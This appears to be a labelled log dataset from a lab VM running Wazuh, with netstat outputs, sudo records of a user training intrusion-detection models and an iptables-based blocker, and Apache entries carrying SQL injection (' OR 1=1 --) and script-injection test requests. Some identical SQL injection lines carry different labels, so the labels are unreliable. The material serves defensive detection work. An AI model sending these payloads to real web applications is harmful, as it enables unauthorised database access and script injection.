+udp 127.0.0.53:53 0.0.0.0:* 602/systemd-resolve
+tcp6 :::80 :::* 855/apache2
+tcp 0.0.0.0:443 0.0.0.0:* 671/node
+tcp 127.0.0.1:631 0.0.0.0:* 640/cupsd
+tcp6 ::1:631 :::* 640/cupsd
+udp 0.0.0.0:631 0.0.0.0:* 748/cups-browsed
+tcp 0.0.0.0:1514 0.0.0.0:* 2490/wazuh-remoted
+tcp 0.0.0.0:1515 0.0.0.0:* 2375/wazuh-authd
+udp 0.0.0.0:5353 0.0.0.0:* 636/avahi-daemon
+udp6 :::5353 :::* 636/avahi-daemon
+tcp6 127.0.0.1:9200 :::* 942/java
+tcp6 127.0.0.1:9300 :::* 942/java
+udp6 :::36420 :::* 636/avahi-daemon
+udp 0.0.0.0:38941 0.0.0.0:* 636/avahi-daemon
+tcp 127.0.0.1:44391 0.0.0.0:* 796/containerd
+tcp 0.0.0.0:55000 0.0.0.0:* 2318/python3
+tcp6 :::55000 :::* 2318/python3,0
+Mar 24 05:22:35 VM sudo[6866]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/wc -l /root/attack_dataset.csv,0
+Mar 24 05:22:35 VM sudo[6866]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:22:35 VM sudo[6866]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:23:06 VM sudo[6871]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:23:06 VM sudo[6871]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/nano /root/log_to_dataset.py,0
+Mar 24 05:23:19 VM sudo[6871]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:23:28 VM sudo[6874]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/log_to_dataset.py,0
+Mar 24 05:23:28 VM sudo[6874]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:23:28 VM sudo[6874]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:23:33 VM sudo[6877]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:23:33 VM sudo[6877]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/wc -l /root/attack_dataset.csv,0
+Mar 24 05:23:33 VM sudo[6877]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:24:08 VM sudo[6880]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:24:08 VM sudo[6880]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/train_model.py,0
+Mar 24 05:24:11 VM sudo[6880]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:24:19 VM sudo[6908]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:24:19 VM sudo[6908]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/bin/bash,0
+Mar 24 05:27:04 VM sudo[6908]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:27:18 VM sudo[6961]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/bin/bash,0
+Mar 24 05:27:18 VM sudo[6961]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:28:19 VM sudo[6961]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:28:56 VM sudo[7010]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/logistic_regression_model.py,0
+Mar 24 05:28:56 VM sudo[7010]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:28:57 VM sudo[7010]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:29:24 VM sudo[7026]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:29:24 VM sudo[7026]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/decision_tree_model.py,0
+Mar 24 05:29:25 VM sudo[7026]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:29:46 VM sudo[7039]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/random_forest_model.py,0
+Mar 24 05:29:46 VM sudo[7039]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:29:47 VM sudo[7039]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:31:35 VM sudo[7094]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:31:35 VM sudo[7094]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/bin/bash,0
+Mar 24 05:32:29 VM sudo[7094]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:32:39 VM sudo[7107]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 train_model.py,0
+Mar 24 05:32:39 VM sudo[7107]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:32:40 VM sudo[7107]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:33:03 VM sudo[7110]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/train_model.py,0
+Mar 24 05:33:03 VM sudo[7110]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:33:04 VM sudo[7110]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:33:24 VM sudo[7130]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/compare_model.py,0
+Mar 24 05:33:24 VM sudo[7130]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:33:24 VM sudo[7130]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:33:33 VM sudo[7133]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/compare_models.py,0
+Mar 24 05:33:33 VM sudo[7133]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 05:33:33 VM sudo[7133]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 05:44:51 VM sudo[7635]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/nano /root/realtime_blocker.py,0
+Mar 24 05:44:51 VM sudo[7635]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+ossec: output: 'netstat listening ports':
+tcp6 :::21 :::* 764/vsftpd
+tcp 0.0.0.0:22 0.0.0.0:* /usr
+tcp6 :::22 :::* /usr
+tcp 0.0.0.0:23 0.0.0.0:* 949/inetd
+tcp 127.0.0.53:53 0.0.0.0:* 612/systemd-resolve
+udp 127.0.0.53:53 0.0.0.0:* 612/systemd-resolve
+tcp6 :::80 :::* 859/apache2
+tcp 127.0.0.1:631 0.0.0.0:* 640/cupsd
+tcp6 ::1:631 :::* 640/cupsd
+udp 0.0.0.0:631 0.0.0.0:* 727/cups-browsed
+tcp 0.0.0.0:1514 0.0.0.0:* 2487/wazuh-remoted
+tcp 0.0.0.0:1515 0.0.0.0:* 2371/wazuh-authd
+udp 0.0.0.0:5353 0.0.0.0:* 638/avahi-daemon
+udp6 :::5353 :::* 638/avahi-daemon
+tcp 127.0.0.1:35469 0.0.0.0:* 782/containerd
+udp6 :::51827 :::* 638/avahi-daemon
+tcp 0.0.0.0:55000 0.0.0.0:* 2315/python3
+tcp6 :::55000 :::* 2315/python3
+udp 0.0.0.0:56097 0.0.0.0:* 638/avahi-daemon,0
+ossec: Manager started.,0
+Mar 24 06:58:09 VM sudo[4963]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 06:58:09 VM sudo[4963]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/realtime_blocker.py,0
+Mar 24 06:58:53 VM pkexec[5604]: pam_unix(polkit-1:session): session opened for user root by (uid=1000),0
+ossec: output: 'netstat listening ports':
+tcp6 :::21 :::* 764/vsftpd
+tcp 0.0.0.0:22 0.0.0.0:* /usr
+tcp6 :::22 :::* /usr
+tcp 0.0.0.0:23 0.0.0.0:* 949/inetd
+tcp 127.0.0.53:53 0.0.0.0:* 612/systemd-resolve
+udp 127.0.0.53:53 0.0.0.0:* 612/systemd-resolve
+tcp6 :::80 :::* 859/apache2
+tcp 0.0.0.0:443 0.0.0.0:* 669/node
+tcp 127.0.0.1:631 0.0.0.0:* 640/cupsd
+tcp6 ::1:631 :::* 640/cupsd
+udp 0.0.0.0:631 0.0.0.0:* 727/cups-browsed
+tcp 0.0.0.0:1514 0.0.0.0:* 2487/wazuh-remoted
+tcp 0.0.0.0:1515 0.0.0.0:* 2371/wazuh-authd
+udp 0.0.0.0:5353 0.0.0.0:* 638/avahi-daemon
+udp6 :::5353 :::* 638/avahi-daemon
+tcp6 127.0.0.1:9200 :::* 953/java
+tcp6 127.0.0.1:9300 :::* 953/java
+tcp 127.0.0.1:35469 0.0.0.0:* 782/containerd
+udp6 :::51827 :::* 638/avahi-daemon
+tcp 0.0.0.0:55000 0.0.0.0:* 2315/python3
+tcp6 :::55000 :::* 2315/python3
+udp 0.0.0.0:56097 0.0.0.0:* 638/avahi-daemon,0
+192.168.56.1 - - [24/Mar/2026:03:09:10 -0400] "GET /?id=%27%20OR%201%3D1%20-- " 200 11173 "-" "curl/7.68.0",0
+192.168.56.1 - - [24/Mar/2026:03:09:19 -0400] "GET /?id=%27%20OR%201%3D1%20-- " 200 11173 "-" "curl/7.68.0",0
+Mar 24 07:09:26 VM sudo[4963]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 07:09:37 VM sudo[7013]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/realtime_blocker.py,0
+Mar 24 07:09:37 VM sudo[7013]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+192.168.56.1 - - [24/Mar/2026:03:09:41 -0400] "GET /?id=%27%20OR%201%3D1%20-- " 200 11173 "-" "curl/7.68.0",0
+Mar 24 07:10:11 VM sudo[7026]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/sbin/iptables -L INPUT -n --line-numbers,0
+Mar 24 07:10:11 VM sudo[7026]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 07:10:11 VM sudo[7026]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+192.168.56.1 - - [24/Mar/2026:03:10:27 -0400] "GET /?id=%27%20OR%201%3D1%20-- " 200 11173 "-" "curl/7.68.0",0
+192.168.56.1 - - [24/Mar/2026:03:11:06 -0400] "GET /?q=<script>alert(1)</script> " 200 11173 "-" "curl/7.68.0",1
+Mar 24 07:11:29 VM sudo[7038]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/sbin/iptables -L INPUT -n --line-numbers,0
+Mar 24 07:11:29 VM sudo[7038]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 07:11:29 VM sudo[7038]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 07:11:39 VM sudo[7041]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/sbin/iptables -D INPUT 1,0
+Mar 24 07:11:39 VM sudo[7041]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 07:11:39 VM sudo[7041]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 07:11:41 VM sudo[7044]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/sbin/iptables -L INPUT -n --line-numbers,0
+Mar 24 07:11:41 VM sudo[7044]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 07:11:41 VM sudo[7044]: pam_unix(sudo:session): session closed for user root,0
+192.168.56.1 - - [24/Mar/2026:03:11:55 -0400] "GET /?q=%3Cscript%3Ealert(1)%3C/script%3E " 200 11173 "-" "curl/7.68.0",1
+Mar 24 07:12:02 VM sudo[7049]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/sbin/iptables -L INPUT -n --line-numbers,0
+Mar 24 07:12:02 VM sudo[7049]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 07:12:02 VM sudo[7049]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 07:12:07 VM sudo[7013]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 07:12:11 VM sudo[7081]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/realtime_blocker.py,0
+Mar 24 07:12:11 VM sudo[7081]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+192.168.56.1 - - [24/Mar/2026:03:12:14 -0400] "GET /?q=%3Cscript%3Ealert(1)%3C/script%3E " 200 11173 "-" "curl/7.68.0",1
+Mar 24 07:12:21 VM sudo[7104]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/sbin/iptables -L INPUT -n --line-numbers,0
+Mar 24 07:12:21 VM sudo[7104]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 07:12:21 VM sudo[7104]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 07:12:23 VM sudo[7108]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/sbin/iptables -D INPUT 1,0
+Mar 24 07:12:23 VM sudo[7108]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 07:12:23 VM sudo[7108]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+ossec: output: 'netstat listening ports':
+tcp6 :::21 :::* 745/vsftpd
+tcp 0.0.0.0:22 0.0.0.0:* /usr
+tcp6 :::22 :::* /usr
+tcp 0.0.0.0:23 0.0.0.0:* 961/inetd
+tcp 127.0.0.53:53 0.0.0.0:* 599/systemd-resolve
+udp 127.0.0.53:53 0.0.0.0:* 599/systemd-resolve
+tcp6 :::80 :::* 807/apache2
+tcp 127.0.0.1:631 0.0.0.0:* 640/cupsd
+tcp6 ::1:631 :::* 640/cupsd
+udp 0.0.0.0:631 0.0.0.0:* 728/cups-browsed
+tcp 0.0.0.0:1514 0.0.0.0:* 2867/wazuh-remoted
+tcp 0.0.0.0:1515 0.0.0.0:* 2475/wazuh-authd
+udp 0.0.0.0:5353 0.0.0.0:* 636/avahi-daemon
+udp6 :::5353 :::* 636/avahi-daemon
+tcp 127.0.0.1:41373 0.0.0.0:* 749/containerd
+udp6 :::45308 :::* 636/avahi-daemon
+udp 0.0.0.0:53347 0.0.0.0:* 636/avahi-daemon
+tcp 0.0.0.0:55000 0.0.0.0:* 2327/python3
+tcp6 :::55000 :::* 2327/python3,0
+ossec: Manager started.,0
+Mar 24 09:31:38 VM systemd[924]: pam_unix(systemd-user:session): session closed for user gdm,0
+Mar 24 09:31:47 VM sudo[3432]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/nano /root/attack_dataset.csv,0
+Mar 24 09:31:47 VM sudo[3432]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 09:31:51 VM sudo[3432]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 09:32:24 VM pkexec[4609]: pam_unix(polkit-1:session): session opened for user root by (uid=1000),0
+Mar 24 09:32:36 VM sudo[4840]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/train_model.py,0
+Mar 24 09:32:36 VM sudo[4840]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 09:32:39 VM sudo[4840]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 09:32:51 VM sudo[5204]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/logistic_regression_model.py,0
+Mar 24 09:32:51 VM sudo[5204]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 09:32:52 VM sudo[5204]: pam_unix(sudo:session): session closed for user root,0
+Mar 24 09:33:07 VM sudo[5555]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/random_forest_model.py,0
+Mar 24 09:33:07 VM sudo[5555]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 24 09:33:08 VM sudo[5555]: pam_unix(sudo:session): session closed for user root,0
+Mar 26 04:01:42 VM sudo[45179]: pam_unix(sudo:session): session closed for user root,0
+Mar 26 04:03:36 VM sudo[50176]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/nano /var/ossec/tec/rules/local_rules.xml,0
+Mar 26 04:03:36 VM sudo[50176]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 26 04:03:44 VM sudo[50176]: pam_unix(sudo:session): session closed for user root,0
+ossec: output: 'netstat listening ports':
+tcp6 :::21 :::* 782/vsftpd
+tcp 0.0.0.0:22 0.0.0.0:* /usr
+tcp6 :::22 :::* /usr
+tcp 0.0.0.0:23 0.0.0.0:* 901/inetd
+tcp 127.0.0.53:53 0.0.0.0:* 610/systemd-resolve
+udp 127.0.0.53:53 0.0.0.0:* 610/systemd-resolve
+tcp6 :::80 :::* 869/apache2
+tcp 127.0.0.1:631 0.0.0.0:* 636/cupsd
+tcp6 ::1:631 :::* 636/cupsd
+udp 0.0.0.0:631 0.0.0.0:* 716/cups-browsed
+tcp 0.0.0.0:1514 0.0.0.0:* 2860/wazuh-remoted
+tcp 0.0.0.0:1515 0.0.0.0:* 2386/wazuh-authd
+tcp 127.0.0.1:3306 0.0.0.0:* 1002/mysqld
+udp 0.0.0.0:5353 0.0.0.0:* 634/avahi-daemon
+udp6 :::5353 :::* 634/avahi-daemon
+tcp 127.0.0.1:33060 0.0.0.0:* 1002/mysqld
+tcp 127.0.0.1:43225 0.0.0.0:* 779/containerd
+udp6 :::46699 :::* 634/avahi-daemon
+tcp 0.0.0.0:55000 0.0.0.0:* 2333/python3
+tcp6 :::55000 :::* 2333/python3
+udp 0.0.0.0:58937 0.0.0.0:* 634/avahi-daemon,0
+ossec: Manager started.,0
+Mar 26 04:07:31 VM pkexec[4600]: pam_unix(polkit-1:session): session opened for user root by (uid=1000),0
+Mar 26 04:07:36 VM sudo[4628]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/nano /var/ossec/etc/rules/local_rules.xml,0
+Mar 26 04:07:36 VM sudo[4628]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 26 04:09:00 VM sudo[4628]: pam_unix(sudo:session): session closed for user root,0
+ossec: output: 'netstat listening ports':
+tcp6 :::21 :::* 782/vsftpd
+tcp 0.0.0.0:22 0.0.0.0:* /usr
+tcp6 :::22 :::* /usr
+tcp 0.0.0.0:23 0.0.0.0:* 901/inetd
+tcp 127.0.0.53:53 0.0.0.0:* 610/systemd-resolve
+udp 127.0.0.53:53 0.0.0.0:* 610/systemd-resolve
+tcp6 :::80 :::* 869/apache2
+tcp 0.0.0.0:443 0.0.0.0:* 661/node
+tcp 127.0.0.1:631 0.0.0.0:* 636/cupsd
+tcp6 ::1:631 :::* 636/cupsd
+udp 0.0.0.0:631 0.0.0.0:* 716/cups-browsed
+tcp 0.0.0.0:1514 0.0.0.0:* 7194/wazuh-remoted
+tcp 0.0.0.0:1515 0.0.0.0:* 7093/wazuh-authd
+tcp 127.0.0.1:3306 0.0.0.0:* 1002/mysqld
+udp 0.0.0.0:5353 0.0.0.0:* 634/avahi-daemon
+udp6 :::5353 :::* 634/avahi-daemon
+tcp6 127.0.0.1:9200 :::* 907/java
+tcp6 127.0.0.1:9300 :::* 907/java
+tcp 127.0.0.1:33060 0.0.0.0:* 1002/mysqld
+tcp 127.0.0.1:43225 0.0.0.0:* 779/containerd
+udp6 :::46699 :::* 634/avahi-daemon
+tcp 0.0.0.0:55000 0.0.0.0:* 7043/python3
+tcp6 :::55000 :::* 7043/python3
+udp 0.0.0.0:58937 0.0.0.0:* 634/avahi-daemon,0
+Mar 26 04:09:47 VM sudo[6856]: pam_unix(sudo:session): session closed for user root,0
+ossec: Manager started.,0
+ossec: output: 'netstat listening ports':
+tcp6 :::21 :::* 793/vsftpd
+tcp 0.0.0.0:22 0.0.0.0:* /usr
+tcp6 :::22 :::* /usr
+tcp 0.0.0.0:23 0.0.0.0:* 950/inetd
+tcp 127.0.0.53:53 0.0.0.0:* 615/systemd-resolve
+udp 127.0.0.53:53 0.0.0.0:* 615/systemd-resolve
+tcp6 :::80 :::* 911/apache2
+tcp 127.0.0.1:631 0.0.0.0:* 643/cupsd
+tcp6 ::1:631 :::* 643/cupsd
+udp 0.0.0.0:631 0.0.0.0:* 734/cups-browsed
+tcp 0.0.0.0:1514 0.0.0.0:* 2546/wazuh-remoted
+tcp 0.0.0.0:1515 0.0.0.0:* 2427/wazuh-authd
+tcp 127.0.0.1:3306 0.0.0.0:* 1229/mysqld
+udp 0.0.0.0:5353 0.0.0.0:* 641/avahi-daemon
+udp6 :::5353 :::* 641/avahi-daemon
+tcp 127.0.0.1:33060 0.0.0.0:* 1229/mysqld
+tcp 127.0.0.1:36893 0.0.0.0:* 820/containerd
+udp6 :::52871 :::* 641/avahi-daemon
+tcp 0.0.0.0:55000 0.0.0.0:* 2368/python3
+tcp6 :::55000 :::* 2368/python3
+udp 0.0.0.0:56484 0.0.0.0:* 641/avahi-daemon,0
+ossec: Manager started.,0
+Mar 26 05:13:42 VM systemd[990]: pam_unix(systemd-user:session): session closed for user gdm,0
+Mar 26 05:14:30 VM pkexec[5261]: pam_unix(polkit-1:session): session opened for user root by (uid=1000),0
+ossec: output: 'netstat listening ports':
+tcp6 :::21 :::* 793/vsftpd
+tcp 0.0.0.0:22 0.0.0.0:* /usr
+tcp6 :::22 :::* /usr
+tcp 0.0.0.0:23 0.0.0.0:* 950/inetd
+tcp 127.0.0.53:53 0.0.0.0:* 615/systemd-resolve
+udp 127.0.0.53:53 0.0.0.0:* 615/systemd-resolve
+tcp6 :::80 :::* 911/apache2
+tcp 0.0.0.0:443 0.0.0.0:* 667/node
+tcp 127.0.0.1:631 0.0.0.0:* 643/cupsd
+tcp6 ::1:631 :::* 643/cupsd
+udp 0.0.0.0:631 0.0.0.0:* 734/cups-browsed
+tcp 0.0.0.0:1514 0.0.0.0:* 2546/wazuh-remoted
+tcp 0.0.0.0:1515 0.0.0.0:* 2427/wazuh-authd
+tcp 127.0.0.1:3306 0.0.0.0:* 1229/mysqld
+udp 0.0.0.0:5353 0.0.0.0:* 641/avahi-daemon
+udp6 :::5353 :::* 641/avahi-daemon
+tcp6 127.0.0.1:9200 :::* 953/java
+tcp6 127.0.0.1:9300 :::* 953/java
+tcp 127.0.0.1:33060 0.0.0.0:* 1229/mysqld
+tcp 127.0.0.1:36893 0.0.0.0:* 820/containerd
+udp 0.0.0.0:52700 0.0.0.0:* 616/systemd-timesyn
+udp6 :::52871 :::* 641/avahi-daemon
+tcp 0.0.0.0:55000 0.0.0.0:* 2368/python3
+tcp6 :::55000 :::* 2368/python3
+udp 0.0.0.0:56484 0.0.0.0:* 641/avahi-daemon,0
+ossec: output: 'netstat listening ports':
+tcp6 :::21 :::* 793/vsftpd
+tcp 0.0.0.0:22 0.0.0.0:* /usr
+tcp6 :::22 :::* /usr
+tcp 0.0.0.0:23 0.0.0.0:* 6931/inetd
+tcp 127.0.0.53:53 0.0.0.0:* 615/systemd-resolve
+udp 127.0.0.53:53 0.0.0.0:* 615/systemd-resolve
+tcp6 :::80 :::* 911/apache2
+tcp 0.0.0.0:443 0.0.0.0:* 667/node
+tcp 127.0.0.1:631 0.0.0.0:* 643/cupsd
+tcp6 ::1:631 :::* 643/cupsd
+udp 0.0.0.0:631 0.0.0.0:* 734/cups-browsed
+tcp 0.0.0.0:1514 0.0.0.0:* 2546/wazuh-remoted
+tcp 0.0.0.0:1515 0.0.0.0:* 2427/wazuh-authd
+tcp 127.0.0.1:3306 0.0.0.0:* 1229/mysqld
+udp 0.0.0.0:5353 0.0.0.0:* 641/avahi-daemon
+udp6 :::5353 :::* 641/avahi-daemon
+tcp6 127.0.0.1:9200 :::* 953/java
+tcp6 127.0.0.1:9300 :::* 953/java
+tcp 127.0.0.1:33060 0.0.0.0:* 1229/mysqld
+tcp 127.0.0.1:36893 0.0.0.0:* 820/containerd
+udp6 :::52871 :::* 641/avahi-daemon
+tcp 0.0.0.0:55000 0.0.0.0:* 2368/python3
+tcp6 :::55000 :::* 2368/python3
+udp 0.0.0.0:56484 0.0.0.0:* 641/avahi-daemon,0
+Mar 26 05:27:13 VM sudo[7470]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/realtime_blocker.py,0
+Mar 26 05:27:13 VM sudo[7470]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+192.168.56.1 - - [26/Mar/2026:01:27:20 -0400] "GET /?id=%27%20OR%201%3D1%20-- " 200 11173 "-" "curl/7.68.0",1
+ossec: output: 'netstat listening ports':
+tcp6 :::21 :::* 802/vsftpd
+tcp 0.0.0.0:22 0.0.0.0:* /usr
+tcp6 :::22 :::* /usr
+tcp 0.0.0.0:23 0.0.0.0:* 943/inetd
+tcp 127.0.0.53:53 0.0.0.0:* 598/systemd-resolve
+udp 127.0.0.53:53 0.0.0.0:* 598/systemd-resolve
+tcp6 :::80 :::* 929/apache2
+tcp 127.0.0.1:631 0.0.0.0:* 1377/cupsd
+tcp6 ::1:631 :::* 1377/cupsd
+udp 0.0.0.0:631 0.0.0.0:* 739/cups-browsed
+tcp 0.0.0.0:1515 0.0.0.0:* 2441/wazuh-authd
+tcp 127.0.0.1:3306 0.0.0.0:* 1376/mysqld
+udp 0.0.0.0:5353 0.0.0.0:* 636/avahi-daemon
+udp6 :::5353 :::* 636/avahi-daemon
+tcp 127.0.0.1:33060 0.0.0.0:* 1376/mysqld
+udp 0.0.0.0:34149 0.0.0.0:* 636/avahi-daemon
+udp6 :::34348 :::* 636/avahi-daemon
+tcp 127.0.0.1:34607 0.0.0.0:* 812/containerd
+tcp 0.0.0.0:55000 0.0.0.0:* 2388/python3
+tcp6 :::55000 :::* 2388/python3,0
+ossec: Manager started.,0
+Mar 30 08:53:01 VM pkexec[6521]: pam_unix(polkit-1:session): session opened for user root by (uid=1000),0
+Mar 30 08:53:08 VM sudo[6742]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/bin/bash,0
+Mar 30 08:53:08 VM sudo[6742]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 30 08:53:14 VM sudo[6742]: pam_unix(sudo:session): session closed for user root,0
+Mar 30 08:54:13 VM sudo[6927]:     seed : TTY=pts/1 ; PWD=/home/seed ; USER=root ; COMMAND=/bin/bash,0
+Mar 30 08:54:13 VM sudo[6927]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 30 08:54:45 VM sudo[6940]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/compare_models.py,0
+Mar 30 08:54:45 VM sudo[6940]: pam_unix(sudo:session): session opened for user root by (uid=0),0
+Mar 30 08:54:45 VM sudo[6940]: pam_unix(sudo:session): session closed for user root,0
